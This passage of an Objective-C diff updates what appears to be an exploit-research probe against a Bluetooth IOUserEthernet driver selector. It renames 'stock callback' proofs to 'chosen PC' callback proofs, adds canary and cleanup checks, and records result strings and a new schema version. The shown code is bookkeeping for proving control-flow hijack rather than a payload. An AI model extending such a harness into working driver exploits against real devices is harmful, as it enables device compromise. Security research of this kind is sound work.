                 CNDPhysicalBluetoothSelectorCaptureLifecycleSample(
@@ -3902,10 +4203,10 @@ cleanup: {
             : (remoteConnectionCreated ? KERN_FAILURE : KERN_SUCCESS);
         report[@"remoteConnectionCloseResult"] = @(connectionClose);
 
-        BOOL interfaceRemovalVerified = !selectorDispatched;
+        BOOL interfaceRemovalVerified = !selectorCallAttempted;
         NSArray<NSDictionary<NSString *, id> *> *interfacesAfterClose = @[];
         NSArray<NSDictionary<NSString *, id> *> *remainingCandidates = @[];
-        if (selectorDispatched && connectionClose == KERN_SUCCESS) {
+        if (selectorCallAttempted && connectionClose == KERN_SUCCESS) {
             for (unsigned int poll = 0;
                  poll < CND_BT_SELECTOR_CLEANUP_POLLS; poll++) {
                 interfacesAfterClose =
@@ -3977,27 +4278,40 @@ cleanup: {
             connectionClose == KERN_SUCCESS && interfaceRemovalVerified &&
             serviceRelease == KERN_SUCCESS && scratchUnmap == 0 &&
             destroyResult == 0 && remoteSessionClosed &&
+            callbackSourceCleanupComplete &&
             callbackObservationCleanupComplete &&
             (![report[@"callbackConsumptionAttempted"] boolValue] ||
                 [report[@"callbackConsumptionCleanupComplete"] boolValue]) &&
             getpid() == callerPID;
         BOOL lifecycleProved = effectProved && cleanupComplete;
-        BOOL stockCallbackProved = lifecycleProved &&
-            [report[@"createdInterfaceStockCheckMultiObserved"] boolValue];
-        BOOL stockCallbackConsumptionProved = stockCallbackProved &&
+        BOOL chosenCallbackSourceProved =
+            chosenCallbackCanary.snapshotCaptured &&
+            chosenCallbackCanary.armed &&
+            chosenCallbackCanary.immediateRestored &&
+            callbackSourceFinalRestored &&
+            [report[@"callbackSourceProducerExact"] boolValue] &&
+            [report[@"callbackSourceChosenInstructionsExact"] boolValue];
+        BOOL chosenCallbackProved = lifecycleProved &&
+            chosenCallbackSourceProved &&
+            [report[@"createdInterfaceExpectedCheckMultiObserved"] boolValue];
+        BOOL chosenCallbackConsumptionProved = chosenCallbackProved &&
             [report[@"callbackConsumptionProved"] boolValue];
         report[@"selectorZeroInterfaceCreationProved"] = @(effectProved);
         report[@"cleanupComplete"] = @(cleanupComplete);
         report[@"bluetoothIOUserEthernetSelectorZeroLifecycleProved"] = @(
             lifecycleProved);
-        report[@"bluetoothIOUserEthernetSelectorZeroStockCallbackLifecycleProved"] = @(
-            stockCallbackProved);
-        report[@"bluetoothIOUserEthernetSelectorZeroStockCallbackConsumptionLifecycleProved"] = @(
-            stockCallbackConsumptionProved);
-        if (stockCallbackConsumptionProved) {
+        report[@"bluetoothIOUserEthernetSelectorZeroStockCallbackLifecycleProved"] = @NO;
+        report[@"bluetoothIOUserEthernetSelectorZeroStockCallbackConsumptionLifecycleProved"] = @NO;
+        report[@"bluetoothIOUserEthernetSelectorZeroChosenPCSourceProved"] = @(
+            chosenCallbackSourceProved);
+        report[@"bluetoothIOUserEthernetSelectorZeroChosenPCCallbackLifecycleProved"] = @(
+            chosenCallbackProved);
+        report[@"bluetoothIOUserEthernetSelectorZeroChosenPCCallbackConsumptionLifecycleProved"] = @(
+            chosenCallbackConsumptionProved);
+        if (chosenCallbackConsumptionProved) {
             report[@"evidenceClass"] = @"physical-proved";
             report[@"result"] =
-                @"physical-bluetooth-iouserethernet-selector-zero-stock-callback-consumption-lifecycle-proved";
+                @"physical-bluetooth-iouserethernet-selector-zero-chosen-pc-callback-consumption-lifecycle-proved";
             report[@"failureStage"] = @"";
         } else {
             report[@"evidenceClass"] = @"physical-negative";
@@ -4005,17 +4319,20 @@ cleanup: {
                 report[@"result"] = cleanupComplete
                     ? @"failed-remotecall-bootstrap-liveness"
                     : @"failed-remotecall-bootstrap-liveness-cleanup";
-            } else if (stockCallbackProved &&
+            } else if (chosenCallbackProved &&
                 ![report[@"callbackConsumptionProved"] boolValue]) {
                 report[@"result"] =
                     [report[@"callbackConsumptionCleanupComplete"] boolValue]
-                    ? @"failed-bluetooth-iouserethernet-stock-callback-consumption"
-                    : @"failed-bluetooth-iouserethernet-stock-callback-consumption-cleanup";
-            } else if (lifecycleProved &&
-                ![report[@"createdInterfaceStockCheckMultiObserved"]
+                    ? @"failed-bluetooth-iouserethernet-chosen-pc-callback-consumption"
+                    : @"failed-bluetooth-iouserethernet-chosen-pc-callback-consumption-cleanup";
+            } else if (lifecycleProved && chosenCallbackSourceProved &&
+                ![report[@"createdInterfaceExpectedCheckMultiObserved"]
                     boolValue]) {
                 report[@"result"] =
-                    @"failed-bluetooth-iouserethernet-stock-callback-observation";
+                    @"failed-bluetooth-iouserethernet-chosen-pc-callback-observation";
+            } else if (!callbackSourceCleanupComplete) {
+                report[@"result"] =
+                    @"failed-bluetooth-iouserethernet-chosen-pc-source-cleanup";
             } else {
                 report[@"result"] = cleanupComplete
                     ? @"failed-bluetooth-iouserethernet-selector-zero"
@@ -4057,7 +4374,7 @@ void CNDPhysicalBluetoothIOUserEthernetSelectorProbeRun(
             &gCNDPhysicalBluetoothSelectorProbeRunning, 0, 1)) {
         NSDictionary *report = @{
             @"schema": @CND_BT_SELECTOR_SCHEMA,
-            @"schemaVersion": @10,
+            @"schemaVersion": @11,
             @"evidenceClass": @"not-run",
             @"result": @"refused-already-running",
         };
